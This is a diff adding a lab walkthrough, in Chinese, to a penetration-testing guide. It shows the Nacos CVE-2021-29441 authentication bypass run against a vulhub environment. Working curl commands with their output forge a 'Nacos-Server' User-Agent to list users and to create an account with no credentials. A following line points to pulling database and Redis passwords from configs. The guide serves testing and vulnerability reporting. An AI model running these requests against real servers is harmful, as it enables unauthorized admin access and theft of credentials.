@@ -10853,6 +10853,42 @@ $ curl -s "http://127.0.0.1:8848/nacos/v1/auth/users?pageNo=1&pageSize=9&search=
 
 回 401/403 而版本 ≤1.4.0，才需要补 `-H "User-Agent: Nacos-Server"`；2.x 版本这个绕过已经封了。
 
+## 实测：一个 User-Agent 就能绕过鉴权（CVE-2021-29441）
+
+环境：vulhub `nacos/CVE-2021-29441`（Nacos 1.4.1 + MySQL 独立模式），8848 起来要等 20 秒左右。
+
+**不带 UA——被挡：**
+
+```bash
+$ curl -s -o /dev/null -w "HTTP %{http_code}\n" \
+    "http://127.0.0.1:8848/nacos/v1/auth/users?pageNo=1&pageSize=9&search=accurate"
+HTTP 403
+```
+
+**加上伪造的 UA——直接放行：**
+
+```bash
+$ curl -s -H "User-Agent: Nacos-Server" \
+    "http://127.0.0.1:8848/nacos/v1/auth/users?pageNo=1&pageSize=9&search=accurate"
+{"totalCount":0,"pageNumber":1,"pagesAvailable":0,"pageItems":[]}
+```
+
+**更进一步，直接建账号（不需要任何凭据）：**
+
+```bash
+$ curl -s -X POST -H "User-Agent: Nacos-Server" \
+    "http://127.0.0.1:8848/nacos/v1/auth/users?username=prooflab&password=Prooflab123"
+{"code":200,"message":"create user ok!","data":null}
+```
+
+**`create user ok!` 这五个字就是拿到后台的证明。** 修完版本号之后，这个 header 校验被去掉了，1.4.2 起不再成立。
+
+三个判读要点：
+
+1. **403 和 200 的差别只在 `User-Agent` 一个头**，所以"访问被拒"不代表不能打，先试试伪装。
+2. **`pageItems` 是空数组也算成功**——空的只是这台机器还没有业务用户，接口本身已经对匿名开放。
+3. **建账号比读账号更能定性**：读是信息泄露，写是权限失守，报告里应该按后者定级。
+
 ## 打通之后能干什么
 
 1. **看配置**：`/nacos/v1/cs/configs?search=accurate&dataId=&group=&pageNo=1&pageSize=99` 直接把微服务的数据库口令、Redis 口令、第三方 key 拉出来，这是最值钱的一步。
